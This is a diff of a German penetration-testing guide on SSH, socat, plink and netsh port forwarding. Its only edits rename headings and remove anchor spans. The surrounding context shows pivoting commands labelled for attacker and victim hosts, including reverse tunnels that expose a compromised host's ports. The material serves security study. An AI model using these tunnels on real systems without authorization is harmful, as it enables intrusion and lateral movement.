@@ -43,7 +43,7 @@ Grafische SSH-Verbindung (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### Remote-Port-zu-Port
+### Remote-Port2Port
 
 Neuen Port auf dem SSH-Server öffnen --> anderer Port
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Port-zu-Port
+### Port2Port
 
 Lokaler Port --> Kompromittierter Host (SSH) --> Third_box:Port
 
@@ -527,7 +527,7 @@ attacker-listener> socat OPENSSL-LISTEN:433,reuseaddr,cert=server.pem,cafile=cli
 victim> socat STDIO OPENSSL-CONNECT:localhost:433,cert=client.pem,cafile=server.crt
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port-1"></span>Remote-Port2Port
+### Remote-Port2Port
 
 Den lokalen SSH-Port (22) mit Port 443 des Angreiferhosts verbinden
 
@@ -552,7 +552,7 @@ echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0
 
 ## Windows netsh
 
-### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
+### Port2Port
 
 Verwenden Sie beim Erstellen oder Ändern persistenter `portproxy`-Regeln einen Kontext mit den erforderlichen Berechtigungen auf dem Host. Microsoft dokumentiert die unten verwendeten Formen zum Hinzufügen, Anzeigen und Löschen von `v4tov4`-Regeln.<sup>[[24]](#references)</sup>
 
